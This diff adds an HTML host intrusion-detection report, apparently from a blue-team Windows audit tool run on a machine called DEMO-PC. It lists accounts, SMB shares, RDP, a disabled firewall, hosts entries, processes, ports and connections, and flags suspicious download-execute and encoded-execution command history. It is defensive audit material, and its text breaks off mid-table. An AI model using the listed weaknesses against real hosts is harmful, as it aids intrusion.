@@ -1,0 +1,1049 @@
+﻿<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>蓝队主机深度入侵检测报告 - DEMO-PC</title>
+<style>
+:root{
+  --bg:#eef2f7; --card:#ffffff; --ink:#1b2735; --muted:#66788c; --line:#dfe6ee;
+  --brand:#0d3b66; --brand2:#1b5f9e;
+  --high:#c62828; --high-bg:#fdecec; --high-line:#f2b3b3;
+  --med:#b85c00; --med-bg:#fff4e2; --med-line:#f4cf94;
+  --low:#1565c0; --low-bg:#e9f2fd; --low-line:#b3d0f2;
+  --info:#546e7a; --info-bg:#eef2f5; --info-line:#cfd8dc;
+}
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{background:var(--bg);color:var(--ink);font-family:"Microsoft YaHei","PingFang SC","Noto Sans CJK SC","Source Han Sans SC",-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;font-size:14px;line-height:1.65}
+.wrap{max-width:1140px;margin:0 auto;padding:0 22px}
+.topbar{background:linear-gradient(135deg,#08233f 0%,#0f3b66 55%,#1a5b99 100%);color:#fff;padding:34px 0 30px;position:relative;overflow:hidden}
+.topbar:after{content:"";position:absolute;right:-120px;top:-120px;width:360px;height:360px;border-radius:50%;background:rgba(255,255,255,.06)}
+.brand{font-size:12px;letter-spacing:2.5px;opacity:.82;text-transform:uppercase}
+.topbar h1{margin:10px 0 4px;font-size:28px;font-weight:700;letter-spacing:1px}
+.topbar .sub{font-size:12px;opacity:.68;letter-spacing:.6px}
+.topbar .tag{display:inline-block;margin-left:10px;padding:1px 10px;border:1px solid rgba(255,255,255,.45);border-radius:999px;font-size:11px;vertical-align:middle;letter-spacing:1px}
+main{padding:22px 0 40px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:12px;box-shadow:0 2px 10px rgba(16,38,62,.05)}
+.meta{margin-top:0;padding:18px 22px}
+.meta-grid{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:12px 22px}
+.meta-item .k{display:block;font-size:12px;color:var(--muted);margin-bottom:2px}
+.meta-item .v{display:block;font-size:14px;font-weight:600;word-break:break-all}
+.meta-item.wide{grid-column:span 2}
+.verdict{margin-top:18px;border-radius:14px;padding:22px 24px;display:flex;gap:24px;align-items:stretch;flex-wrap:wrap;border:1px solid var(--line);background:var(--card)}
+.verdict.high{background:linear-gradient(135deg,#fff8f8,#fde9e9);border-color:var(--high-line)}
+.verdict.med{background:linear-gradient(135deg,#fffaf3,#ffeeda);border-color:var(--med-line)}
+.verdict.low{background:linear-gradient(135deg,#f6faff,#e4eefb);border-color:var(--low-line)}
+.verdict.safe{background:linear-gradient(135deg,#f5fbf7,#e3f3e9);border-color:#b5dcc5}
+.verdict-left{flex:1 1 420px;min-width:280px}
+.vlabel{font-size:12px;color:var(--muted);letter-spacing:1px}
+.vlevel{font-size:40px;font-weight:800;letter-spacing:2px;line-height:1.25;margin:2px 0 4px}
+.verdict.high .vlevel{color:var(--high)}
+.verdict.med .vlevel{color:var(--med)}
+.verdict.low .vlevel{color:var(--low)}
+.verdict.safe .vlevel{color:#1e7d4f}
+.vdesc{font-size:14px;color:#33475c;max-width:640px}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;flex:1 1 380px;align-content:center}
+.stat{border-radius:10px;padding:12px 8px;text-align:center;background:rgba(255,255,255,.72);border:1px solid rgba(0,0,0,.05)}
+.stat .n{font-size:28px;font-weight:800;line-height:1.2}
+.stat .t{font-size:12px;color:var(--muted)}
+.stat.h .n{color:var(--high)} .stat.m .n{color:var(--med)} .stat.l .n{color:var(--low)} .stat.i .n{color:var(--info)}
+.notice{margin-top:14px;padding:12px 16px;border-radius:10px;font-size:13px;background:#fff8e1;border:1px solid #ffe08a;color:#6d4c00}
+.notice b{font-weight:700}
+h2.sec{font-size:19px;margin:32px 0 12px;padding-left:12px;border-left:4px solid var(--brand2);line-height:1.3}
+h2.sec .en{font-size:12px;color:var(--muted);font-weight:400;margin-left:8px;letter-spacing:.5px}
+.overview{padding:6px 0 2px;overflow-x:auto}
+.tbl{width:100%;border-collapse:collapse;font-size:13px}
+.tbl th{background:#eef3f9;color:#2c4057;text-align:left;font-weight:600;padding:9px 12px;border-bottom:1px solid var(--line);white-space:nowrap}
+.tbl td{padding:8px 12px;border-bottom:1px solid #edf1f6;vertical-align:top}
+.tbl tr:last-child td{border-bottom:none}
+.tbl tr:hover td{background:#f8fbff}
+.tbl .mono{font-family:Consolas,"SFMono-Regular",Menlo,"Courier New",monospace;font-size:12px;word-break:break-all;white-space:normal}
+.tbl a{color:var(--brand2);text-decoration:none;font-weight:600}
+.tbl a:hover{text-decoration:underline}
+.empty-ok{padding:18px 20px;color:#1e7d4f;background:#f3fbf6;border:1px solid #c6e6d2;border-radius:10px;font-size:13.5px}
+.filterbar{display:flex;flex-wrap:wrap;gap:10px;align-items:center;margin:22px 0 4px;padding:12px 16px;background:var(--card);border:1px solid var(--line);border-radius:12px}
+.filterbar .fl{font-size:12.5px;color:var(--muted);margin-right:2px}
+.fbtn{border:1px solid var(--line);background:#fff;color:#3b4f66;border-radius:999px;padding:5px 16px;font-size:13px;cursor:pointer;transition:.15s}
+.fbtn:hover{border-color:#9db7d3}
+.fbtn.active{background:var(--brand);border-color:var(--brand);color:#fff;font-weight:600}
+.fbtn[data-sev="HIGH"].active{background:var(--high);border-color:var(--high)}
+.fbtn[data-sev="MEDIUM"].active{background:var(--med);border-color:var(--med)}
+.fbtn[data-sev="LOW"].active{background:var(--low);border-color:var(--low)}
+.fbtn[data-sev="INFO"].active{background:var(--info);border-color:var(--info)}
+.filterbar input{flex:1 1 200px;min-width:180px;padding:6px 12px;border:1px solid var(--line);border-radius:999px;font-size:13px;outline:none}
+.filterbar input:focus{border-color:var(--brand2);box-shadow:0 0 0 2px rgba(27,95,158,.12)}
+.module{margin-top:20px;background:var(--card);border:1px solid var(--line);border-radius:14px;box-shadow:0 2px 10px rgba(16,38,62,.05);overflow:hidden}
+.module-head{display:flex;align-items:center;gap:12px;flex-wrap:wrap;padding:14px 18px;background:linear-gradient(90deg,#f3f7fb,#fbfdff);border-bottom:1px solid var(--line)}
+.mod-chip{display:inline-flex;align-items:center;justify-content:center;min-width:44px;height:30px;padding:0 8px;border-radius:7px;background:var(--brand);color:#fff;font-weight:700;font-size:13px;letter-spacing:1px;font-family:Consolas,monospace}
+.module-head h3{margin:0;font-size:16.5px;font-weight:700}
+.mod-sub{font-size:12px;color:var(--muted);flex:1 1 240px}
+.mod-badges{display:flex;gap:6px;flex-wrap:wrap}
+.mini{font-size:12px;padding:1px 9px;border-radius:999px;font-weight:600;white-space:nowrap}
+.mini.h{background:var(--high-bg);color:var(--high)}
+.mini.m{background:var(--med-bg);color:var(--med)}
+.mini.l{background:var(--low-bg);color:var(--low)}
+.mini.i{background:var(--info-bg);color:var(--info)}
+.mod-body{padding:4px 14px 14px}
+.finding{border:1px solid var(--line);border-left-width:4px;border-radius:10px;margin-top:12px;background:#fff;overflow:hidden}
+.finding.sev-HIGH{border-left-color:var(--high)}
+.finding.sev-MEDIUM{border-left-color:var(--med)}
+.finding.sev-LOW{border-left-color:var(--low)}
+.finding.sev-INFO{border-left-color:#90a4ae}
+.f-head{display:flex;align-items:center;gap:10px;flex-wrap:wrap;padding:10px 14px;background:#fafcfe;border-bottom:1px solid #edf1f6}
+.badge{font-size:12px;font-weight:700;padding:2px 10px;border-radius:6px;white-space:nowrap}
+.b-high{background:var(--high);color:#fff}
+.b-med{background:#e06c00;color:#fff}
+.b-low{background:var(--low);color:#fff}
+.b-info{background:#78909c;color:#fff}
+.f-id{font-family:Consolas,monospace;font-size:12.5px;color:var(--muted);font-weight:600}
+.f-title{font-size:14.5px;font-weight:700;color:#1e2f42;flex:1 1 300px}
+.f-body{padding:10px 14px 14px}
+.f-label{font-size:12px;color:var(--muted);font-weight:600;letter-spacing:.5px;margin-bottom:4px}
+.finding pre{margin:0 0 10px;padding:12px 14px;background:#0e1a29;color:#d6e2ee;border-radius:8px;font-family:Consolas,"SFMono-Regular",Menlo,"Courier New",monospace;font-size:12.5px;line-height:1.6;white-space:pre-wrap;word-break:break-all;max-height:360px;overflow:auto}
+.advice{background:#f4f8fc;border:1px solid #dbe7f3;border-radius:8px;padding:10px 14px}
+.advice .f-label{color:#1a5a96}
+.advice p{margin:0;font-size:13.5px;color:#2b3e52}
+.mod-empty{padding:16px 6px 8px;color:#1e7d4f;font-size:13.5px}
+.mod-empty-filter{padding:14px 6px 8px;color:var(--muted);font-size:13px}
+.tbl-wrap{background:var(--card);border:1px solid var(--line);border-radius:12px;overflow:hidden;box-shadow:0 2px 10px rgba(16,38,62,.05)}
+.chead{padding:14px 18px 0;font-size:13px;color:var(--muted)}
+.chip{display:inline-block;font-size:12px;padding:1px 9px;border-radius:999px;font-weight:600;white-space:nowrap}
+.chip.ok{background:#e8f6ee;color:#1e7d4f}
+.chip.skip{background:#eceff1;color:#607d8b}
+.sec-note{font-size:12.5px;color:var(--muted);margin:6px 0 10px}
+.guide{padding:18px 22px}
+.guide h4{margin:16px 0 8px;font-size:15px}
+.guide h4:first-child{margin-top:0}
+.guide ol{margin:6px 0 0;padding-left:22px}
+.guide li{margin-bottom:6px}
+.guide p{margin:6px 0}
+.guide code{font-family:Consolas,monospace;font-size:12.5px;background:#eef3f9;padding:1px 5px;border-radius:4px}
+footer{padding:26px 0 40px;text-align:center;color:var(--muted);font-size:12px;line-height:1.9}
+@media (max-width:860px){
+  .meta-grid{grid-template-columns:repeat(2,minmax(0,1fr))}
+  .stats{grid-template-columns:repeat(4,1fr)}
+  .topbar h1{font-size:22px}
+  .vlevel{font-size:32px}
+}
+@media (max-width:520px){
+  .meta-grid{grid-template-columns:1fr}
+  .stats{grid-template-columns:repeat(2,1fr)}
+}
+@media print{
+  body{background:#fff}
+  .topbar{padding:18px 0}
+  .filterbar{display:none}
+  .card,.module,.tbl-wrap,.finding{box-shadow:none}
+  .finding{break-inside:avoid;page-break-inside:avoid}
+  .module{break-inside:auto}
+  .finding pre{max-height:none}
+}
+</style>
+</head>
+<body>
+<header class="topbar"><div class="wrap">
+  <div class="brand">BLUEHUNT · 蓝队主机深度入侵检测<span class="tag">Windows · 攻防演习蓝队自查</span></div>
+  <h1>主机深度入侵检测报告</h1>
+  <div class="sub">Host Deep Intrusion Detection Report (Windows) &nbsp;|&nbsp; 只读采集 · 自动研判 · 证据可追溯</div>
+</div></header>
+<main class="wrap">
+  <section class="card meta"><div class="meta-grid">
+    <div class="meta-item"><span class="k">报告编号</span><span class="v">BH-20261217_111725-DEMO-PC</span></div>
+    <div class="meta-item"><span class="k">目标主机</span><span class="v">DEMO-PC</span></div>
+    <div class="meta-item"><span class="k">主机 IP</span><span class="v">10.10.10.128, 10.10.20.1, 10.10.0.9</span></div>
+    <div class="meta-item"><span class="k">执行用户</span><span class="v">DEMO-PC\demo（管理员：否）</span></div>
+    <div class="meta-item wide"><span class="k">操作系统</span><span class="v">Microsoft Windows 11 家庭版 中文版 (10.0.26300, Build 26300) 64 位</span></div>
+    <div class="meta-item"><span class="k">内核/构建版本</span><span class="v">Windows NT 10.0.26300 Build 26300 64 位</span></div>
+    <div class="meta-item"><span class="k">运行环境</span><span class="v">是（虚拟化环境）</span></div>
+    <div class="meta-item"><span class="k">系统启动时间</span><span class="v">2026-12-16 16:59:24</span></div>
+    <div class="meta-item"><span class="k">排查模式</span><span class="v">standard</span></div>
+    <div class="meta-item"><span class="k">排查时间</span><span class="v">2026-12-17 11:17:25</span></div>
+    <div class="meta-item"><span class="k">排查耗时</span><span class="v">52 秒</span></div>
+    <div class="meta-item"><span class="k">工具版本</span><span class="v">BlueHuntWin v1.0.0</span></div>
+  </div></section>
+  <section class="verdict med">
+    <div class="verdict-left">
+      <div class="vlabel">综合风险等级 / OVERALL RISK</div>
+      <div class="vlevel">中危</div>
+      <div class="vdesc">主机存在中危风险项或可疑配置，不能排除被入侵可能，请结合业务逐项核实与确认。</div>
+    </div>
+    <div class="stats">
+      <div class="stat h"><div class="n">0</div><div class="t">高危</div></div>
+      <div class="stat m"><div class="n">5</div><div class="t">中危</div></div>
+      <div class="stat l"><div class="n">4</div><div class="t">低危</div></div>
+      <div class="stat i"><div class="n">26</div><div class="t">提示</div></div>
+    </div>
+  </section>
+  <div class="sec-note">检查项：共 45 项，已执行 42 项，跳过 3 项。观察窗口：近 7 天；日志检索：近 7 天。本报告为只读采集结果，未对主机做任何修改。</div>
+  <div class="notice"><b>提示：</b>本次排查未以管理员权限运行，部分需要管理员权限的检查项已跳过（详见「已执行的排查命令清单」）。建议右键「以管理员身份运行」后重新排查，以获得完整结果。</div>
+  <h2 class="sec" id="sec-overview">一、重点发现速览<span class="en">Key Findings</span></h2>
+  <div class="card overview"><table class="tbl">
+    <thead><tr><th style="width:110px">编号</th><th style="width:80px">等级</th><th style="width:150px">所属模块</th><th>发现项</th></tr></thead><tbody>
+      <tr><td><a href="#f-FILE-002">FILE-002</a></td><td><span class="badge b-med">中危</span></td><td>文件与 Web 安全</td><td>System32 目录存在非微软签名的有效签名可执行文件</td></tr>
+      <tr><td><a href="#f-FILE-004">FILE-004</a></td><td><span class="badge b-med">中危</span></td><td>文件与 Web 安全</td><td>临时/下载目录发现 8 个需关注的可执行文件或脚本（另有 34 个微软有效签名的安装程序/系统组件已自动忽略）</td></tr>
+      <tr><td><a href="#f-LOG-004">LOG-004</a></td><td><span class="badge b-med">中危</span></td><td>日志与命令历史</td><td>命令历史命中可疑特征：下载执行</td></tr>
+      <tr><td><a href="#f-LOG-005">LOG-005</a></td><td><span class="badge b-med">中危</span></td><td>日志与命令历史</td><td>命令历史命中可疑特征：编码执行</td></tr>
+      <tr><td><a href="#f-NET-004">NET-004</a></td><td><span class="badge b-med">中危</span></td><td>网络与端口</td><td>所有 Windows 防火墙配置文件均未启用</td></tr>
+      <tr><td><a href="#f-ACC-002">ACC-002</a></td><td><span class="badge b-low">低危</span></td><td>账号与访问控制</td><td>未限制匿名访问（RestrictAnonymous=0）</td></tr>
+      <tr><td><a href="#f-FILE-001">FILE-001</a></td><td><span class="badge b-low">低危</span></td><td>文件与 Web 安全</td><td>关键系统/公共目录近 7 天存在 240 个变更文件</td></tr>
+      <tr><td><a href="#f-LOG-001">LOG-001</a></td><td><span class="badge b-low">低危</span></td><td>日志与命令历史</td><td>近期存在服务安装记录（事件 7045，共 19 条）</td></tr>
+      <tr><td><a href="#f-NET-003">NET-003</a></td><td><span class="badge b-low">低危</span></td><td>网络与端口</td><td>hosts 文件存在自定义解析记录</td></tr>
+    </tbody></table></div>
+  <h2 class="sec" id="sec-findings">二、风险发现与证据详情<span class="en">Findings &amp; Evidence</span></h2>
+  <div class="filterbar"><span class="fl">按等级筛选：</span>
+    <button type="button" class="fbtn active" data-sev="ALL">全部</button>
+    <button type="button" class="fbtn" data-sev="HIGH">高危</button>
+    <button type="button" class="fbtn" data-sev="MEDIUM">中危</button>
+    <button type="button" class="fbtn" data-sev="LOW">低危</button>
+    <button type="button" class="fbtn" data-sev="INFO">提示</button>
+    <input id="kw" type="search" placeholder="输入关键字过滤发现项（编号/标题/证据/建议）...">
+  </div>
+  <section class="module" id="mod-SYS">
+    <div class="module-head">
+      <span class="mod-chip">SYS</span>
+      <h3>系统与主机信息</h3>
+      <span class="mod-sub">本模块共 1 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini i">提示 1</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-INFO" id="f-SYS-001" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">SYS-001</span>
+          <span class="f-title">运行环境与虚拟化/容器识别结果</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>运行环境：是（虚拟化环境）
+Manufacturer : XIAOMI
+Model        : REDMI Book Pro 14 2025
+HypervisorPresent : True
+BIOS : XIAOMI / RMAAR4B0P0707
+
+--- 虚拟化/容器相关服务 ---
+（无）
+--- 虚拟化/容器相关进程 ---
+（无）
+--- 容器相关环境变量 ---
+（无）</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-ACC">
+    <div class="module-head">
+      <span class="mod-chip">ACC</span>
+      <h3>账号与访问控制</h3>
+      <span class="mod-sub">本模块共 6 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini l">低危 1</span>
+        <span class="mini i">提示 5</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-LOW" id="f-ACC-002" data-sev="LOW">
+        <div class="f-head">
+          <span class="badge b-low">低危</span>
+          <span class="f-id">ACC-002</span>
+          <span class="f-title">未限制匿名访问（RestrictAnonymous=0）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>HKLM\SYSTEM\CurrentControlSet\Control\Lsa\RestrictAnonymous = 0</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>如非兼容性要求，建议启用 RestrictAnonymous=1 及 RestrictAnonymousSAM=1，减少匿名会话可获取的账号/共享信息。</p></div>
+        </div></article>
+      <article class="finding sev-INFO" id="f-ACC-001" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">ACC-001</span>
+          <span class="f-title">本地账号与管理员组成员清单</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>--- 本地账号（6 个）---
+demo                  Enabled=True  SID=S-1-5-21-2283051488-2084827794-3833277713-1001 LastLogon=2026-12-17 11:05 PwdLastSet=2025-07-03 09:47 Desc=
+Administrator          Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-500 LastLogon=2025-05-14 03:11 PwdLastSet=-                Desc=管理计算机(域)的内置帐户
+DefaultAccount         Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-503 LastLogon=-                PwdLastSet=-                Desc=系统管理的用户帐户。
+Guest                  Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-501 LastLogon=-                PwdLastSet=-                Desc=供来宾访问计算机或访问域的内置帐户
+WDAGUtilityAccount     Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-504 LastLogon=-                PwdLastSet=2025-05-14 02:45 Desc=系统为 Windows Defender 应用程序防护方案管理和使用的用户帐户。
+WsiAccount             Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-1004 LastLogon=2025-11-20 10:52 PwdLastSet=2025-11-20 10:52 Desc=由系统托管并用于 Web 登录方案的用户帐户。
+--- Administrators 组成员（2 个）---
+  DEMO-PC\demo  [用户/MicrosoftAccount]
+  ybct\Administrator  [用户/Local]</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-ACC-003" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">ACC-003</span>
+          <span class="f-title">认证与凭据配置摘要</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>WDigest\UseLogonCredential     = 0
+Winlogon\AutoAdminLogon        = 0
+Winlogon\DefaultUserName       = 
+SecurityProviders              = credssp.dll
+Lsa\LimitBlankPasswordUse      = 1
+Lsa\NoLmHash                   = 1
+Lsa\RestrictAnonymous          = 0</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-ACC-004" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">ACC-004</span>
+          <span class="f-title">远程桌面（RDP）已启用</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>RDP 端口=3389，NLA 已启用 (UserAuthentication=1)，Remote Desktop Users=无</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-ACC-005" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">ACC-005</span>
+          <span class="f-title">当前交互会话与账号登录概况</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>--- query user ---
+ERROR: 使用“0”个参数调用“Start”时发生异常:“系统找不到指定的文件。”
+
+--- Win32_NetworkLoginProfile（最近登录） ---
+DEMO-PC\demo                               LastLogon=2026-12-17 11:05 Logons=0     BadPwd=0
+
+--- 本地账号最后登录 ---
+demo                  LastLogon=2026-12-17 11:05 Enabled=True
+Administrator          LastLogon=2025-05-14 03:11 Enabled=False
+DefaultAccount         LastLogon=-                Enabled=False
+Guest                  LastLogon=-                Enabled=False
+WDAGUtilityAccount     LastLogon=-                Enabled=False
+WsiAccount             LastLogon=2025-11-20 10:52 Enabled=False</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-ACC-006" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">ACC-006</span>
+          <span class="f-title">SMB 共享与会话清单</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>--- SMB 共享 ---
+ADMIN$                   Path=C:\Windows                                    Description=远程管理
+C$                       Path=C:\                                           Description=默认共享
+D$                       Path=D:\                                           Description=默认共享
+E$                       Path=E:\                                           Description=默认共享
+F$                       Path=F:\                                           Description=默认共享
+IPC$                     Path=                                              Description=远程 IPC
+
+--- SMB 会话 ---
+（无活动会话）
+
+--- SMB 连接 ---
+（无）
+
+LanmanServer\Parameters\RestrictNullSessAccess = 1
+LanmanServer\Parameters\AutoShareWks = </pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-PRO">
+    <div class="module-head">
+      <span class="mod-chip">PRO</span>
+      <h3>进程与驱动</h3>
+      <span class="mod-sub">本模块共 1 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini i">提示 1</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-INFO" id="f-PRO-001" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">PRO-001</span>
+          <span class="f-title">进程快照概况（共 407 个进程）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>PID=31252 vmware-vmx.exe 内存=1783MB 命令=
+PID=4872 Memory Compression 内存=1305MB 命令=
+PID=13540 explorer.exe 内存=462MB 命令=C:\Windows\Explorer.EXE
+PID=12112 MsMpEng.exe 内存=452MB 命令=
+PID=20964 dwm.exe 内存=445MB 命令=
+PID=26160 WXWork.exe 内存=430MB 命令=&quot;D:\xiaomiSoftstore\qiyeWeChat\WeCom\WXWork\WXWork.exe&quot;
+PID=15620 DoubaoWork.exe 内存=427MB 命令=&quot;D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe&quot; --type=renderer --enable-exception-guard-sandbox --no...
+PID=33204 explorer.exe 内存=418MB 命令=C:\Windows\Explorer.EXE</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-NET">
+    <div class="module-head">
+      <span class="mod-chip">NET</span>
+      <h3>网络与端口</h3>
+      <span class="mod-sub">本模块共 4 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini m">中危 1</span>
+        <span class="mini l">低危 1</span>
+        <span class="mini i">提示 2</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-MEDIUM" id="f-NET-004" data-sev="MEDIUM">
+        <div class="f-head">
+          <span class="badge b-med">中危</span>
+          <span class="f-id">NET-004</span>
+          <span class="f-title">所有 Windows 防火墙配置文件均未启用</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>Domain: Enabled=False
+Private: Enabled=False
+Public: Enabled=False</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>建议至少启用域/专用/公用配置文件防火墙，并仅放行必要业务端口与可信来源 IP。</p></div>
+        </div></article>
+      <article class="finding sev-LOW" id="f-NET-003" data-sev="LOW">
+        <div class="f-head">
+          <span class="badge b-low">低危</span>
+          <span class="f-id">NET-003</span>
+          <span class="f-title">hosts 文件存在自定义解析记录</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>10.10.30.60 app.demo.example.com
+127.0.0.1 dns.demo.example.com</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>攻击者可能通过篡改 hosts 劫持域名解析；请确认每条记录是否为业务所需，陌生域名或指向内网/公网可疑 IP 的记录应立即还原并排查修改来源。</p></div>
+        </div></article>
+      <article class="finding sev-INFO" id="f-NET-001" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">NET-001</span>
+          <span class="f-title">监听端口与所属进程清单（共 132 条）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>tcp  ::                           :135    PID=2036   svchost
+tcp  0.0.0.0                      :135    PID=2036   svchost
+tcp  10.10.20.1                :139    PID=4      System
+tcp  10.10.10.128                :139    PID=4      System
+tcp  10.10.0.9                      :139    PID=4      System
+tcp  ::                           :445    PID=4      System
+tcp  0.0.0.0                      :902    PID=11248  vmware-authd
+tcp  0.0.0.0                      :912    PID=11248  vmware-authd
+tcp  127.0.0.1                    :1000   PID=10380  sdp_engine
+tcp  127.0.0.1                    :3301   PID=10380  sdp_engine
+tcp  127.0.0.1                    :3401   PID=10380  sdp_engine
+tcp  127.0.0.1                    :3601   PID=10380  sdp_engine
+tcp  127.0.0.1                    :4709   PID=3636   wpscloudsvr
+tcp  0.0.0.0                      :5040   PID=8536   svchost
+tcp  0.0.0.0                      :5468   PID=18768  PrintService
+tcp  0.0.0.0                      :5469   PID=18768  PrintService
+tcp  0.0.0.0                      :5470   PID=8404   LptService
+tcp  ::                           :5472   PID=9948   UsbService64
+tcp  0.0.0.0                      :5473   PID=9948   UsbService64
+tcp  0.0.0.0                      :5475   PID=9948   UsbService64
+tcp  0.0.0.0                      :5476   PID=8740   ComService64
+tcp  10.10.10.128                :5792   PID=26160  WXWork
+tcp  127.0.0.1                    :6626   PID=648    SHXIPassGuardXInput
+tcp  ::1                          :6626   PID=648    SHXIPassGuardXInput
+tcp  127.0.0.1                    :6636   PID=30536  SHXISignServer
+tcp  ::1                          :6636   PID=30536  SHXISignServer
+tcp  127.0.0.1                    :6806   PID=30280  SiYuan-Kernel
+tcp  ::                           :7680   PID=25596  svchost
+tcp  ::                           :9001   PID=9972   SpaceAgent
+tcp  127.0.0.1                    :9528   PID=9756   GoodixSessionService
+tcp  127.0.0.1                    :9731   PID=9184   iProtectSvc
+tcp  127.0.0.1                    :9882   PID=26160  WXWork
+tcp  127.0.0.1                    :9883   PID=26160  WXWork
+tcp  127.0.0.1                    :10000  PID=15636  YunDetectService
+tcp  127.0.0.1                    :10145  PID=9724   SangforPromoteService
+...（共 132 条，完整清单见 evidence/04_net_listen.txt）</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-NET-002" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">NET-002</span>
+          <span class="f-title">公网已建立连接概况（共 39 条）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>tcp  10.10.10.128         :59965  -&gt; 221.194.130.73              :443    PID=23556  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :59962  -&gt; 221.204.10.183              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :59958  -&gt; 116.179.55.142              :443    PID=17296  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :56562  -&gt; 221.194.130.73              :443    PID=23556  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :54860  -&gt; 221.204.15.57               :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+tcp  10.10.10.128         :49597  -&gt; 157.255.202.42              :443    PID=26160  WXWork  D:\xiaomiSoftstore\qiyeWeChat\WeCom\WXWork\WXWork.exe
+tcp  10.10.10.128         :49596  -&gt; 106.9.252.205               :443    PID=30448  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :45950  -&gt; 223.167.82.188              :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+tcp  10.10.10.128         :45949  -&gt; 221.204.15.57               :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+tcp  10.10.10.128         :45928  -&gt; 116.179.55.173              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :45927  -&gt; 221.204.65.76               :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :45925  -&gt; 116.179.55.149              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :45924  -&gt; 101.126.77.65               :443    PID=23324  wps  
